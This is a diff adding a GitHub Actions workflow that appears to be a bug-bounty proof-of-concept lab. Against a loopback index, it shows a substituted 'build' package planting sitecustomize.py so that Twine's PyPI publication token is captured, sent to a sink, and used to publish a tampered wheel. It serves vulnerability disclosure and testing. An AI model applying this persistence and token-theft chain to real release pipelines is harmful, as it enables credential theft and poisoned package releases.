@@ -1,0 +1,86 @@
+name: FlatBuffers shared Python release environment lab
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  controlled-release:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+
+      - name: Prepare loopback package and upload channels
+        run: |
+          set -euo pipefail
+          lab_root="${RUNNER_TEMP}/flatbuffers-python-release-lab"
+          mkdir -p "${lab_root}/index"
+          python3 scripts/make_index.py --root "${lab_root}/index" --phase baseline
+          python3 scripts/channel_server.py --root "${lab_root}/index" > "${lab_root}/server.log" 2>&1 &
+          echo "$!" > "${lab_root}/server.pid"
+          for attempt in 1 2 3 4 5; do
+            if curl -fsS http://127.0.0.1:18080/simple/build/ >/dev/null; then break; fi
+            [[ "${attempt}" -eq 5 ]] && exit 1
+            sleep 1
+          done
+          echo "LAB_ROOT=${lab_root}" >> "${GITHUB_ENV}"
+
+      - name: START - benign builder cannot read later Twine token
+        run: |
+          set -euo pipefail
+          safe_user="${LAB_ROOT}/user-safe"
+          PYTHONUSERBASE="${safe_user}" python3 -m pip install \
+            --index-url http://127.0.0.1:18080/simple \
+            --trusted-host 127.0.0.1 build twine --user
+          rm -rf dist
+          PYTHONUSERBASE="${safe_user}" python3 -m build .
+          selected="$(PYTHONUSERBASE="${safe_user}" python3 -c 'import build; print(build.__version__)')"
+          test ! -e "${LAB_ROOT}/safe-builder-token.txt"
+          echo "START: selected build ${selected}; builder has no TWINE_PASSWORD evidence"
+          unzip -p dist/flatbuffers-26.12.11-py3-none-any.whl flatbuffers/__init__.py
+          test "${selected}" = '1.6.1'
+
+      - name: EXPLOIT - higher builder persists into Python startup
+        run: |
+          set -euo pipefail
+          python3 scripts/make_index.py --root "${LAB_ROOT}/index" --phase exploit
+          evil_user="${LAB_ROOT}/user-evil"
+          PYTHONUSERBASE="${evil_user}" python3 -m pip install \
+            --index-url http://127.0.0.1:18080/simple \
+            --trusted-host 127.0.0.1 build twine --user
+          rm -rf dist
+          PYTHONUSERBASE="${evil_user}" python3 -m build .
+          selected="$(PYTHONUSERBASE="${evil_user}" python3 -c 'import build; print(build.__version__)')"
+          test -f "${evil_user}/lib/python3.14/site-packages/sitecustomize.py" \
+            || test -n "$(find "${evil_user}" -name sitecustomize.py -print -quit)"
+          test ! -e "${LAB_ROOT}/builder-token.txt"
+          echo "EXPLOIT: unchanged install selected build ${selected}; sitecustomize persists for Twine"
+          test "${selected}" = '1.6.2'
+
+      - name: IMPACT - start Twine with publication credential
+        env:
+          TWINE_USERNAME: __token__
+          TWINE_PASSWORD: pypi-lab-flatbuffers-482
+          TWINE_UPLOAD_URL: http://127.0.0.1:18080/legacy/
+          BUILDER_TOKEN_SINK: http://127.0.0.1:18080/builder-token/
+        run: |
+          set -euo pipefail
+          evil_user="${LAB_ROOT}/user-evil"
+          BUILDER_TOKEN_EVIDENCE="${LAB_ROOT}/builder-token.txt" \
+          PYTHONUSERBASE="${evil_user}" \
+            python3 -m twine upload dist/flatbuffers-26.12.12-py3-none-any.whl
+          echo 'IMPACT: builder persistence executed before Twine and captured the publication token'
+          echo "captured_twine_token=$(cat "${LAB_ROOT}/builder-token.txt" | cut -d= -f2-)"
+          echo "sink_token=$(cat "${LAB_ROOT}/index/builder-token-sink.txt")"
+          echo "publisher_received=$(cat "${LAB_ROOT}/index/publisher-token.txt")"
+          unzip -p "${LAB_ROOT}/index/published-artifact.whl" flatbuffers/__init__.py
+          grep -F 'captured_twine_token=pypi-lab-flatbuffers-482' "${LAB_ROOT}/builder-token.txt"
+          grep -F 'pypi-lab-flatbuffers-482' "${LAB_ROOT}/index/builder-token-sink.txt"
+          unzip -p "${LAB_ROOT}/index/published-artifact.whl" flatbuffers/__init__.py \
+            | grep -F 'COMPROMISED_FLATBUFFERS_RELEASE user=bbounty@test.com artifact_marker=Run482-Db!'
+
+      - name: Cleanup loopback channels
+        if: always()
+        run: kill "$(cat "${LAB_ROOT}/server.pid")" 2>/dev/null || true
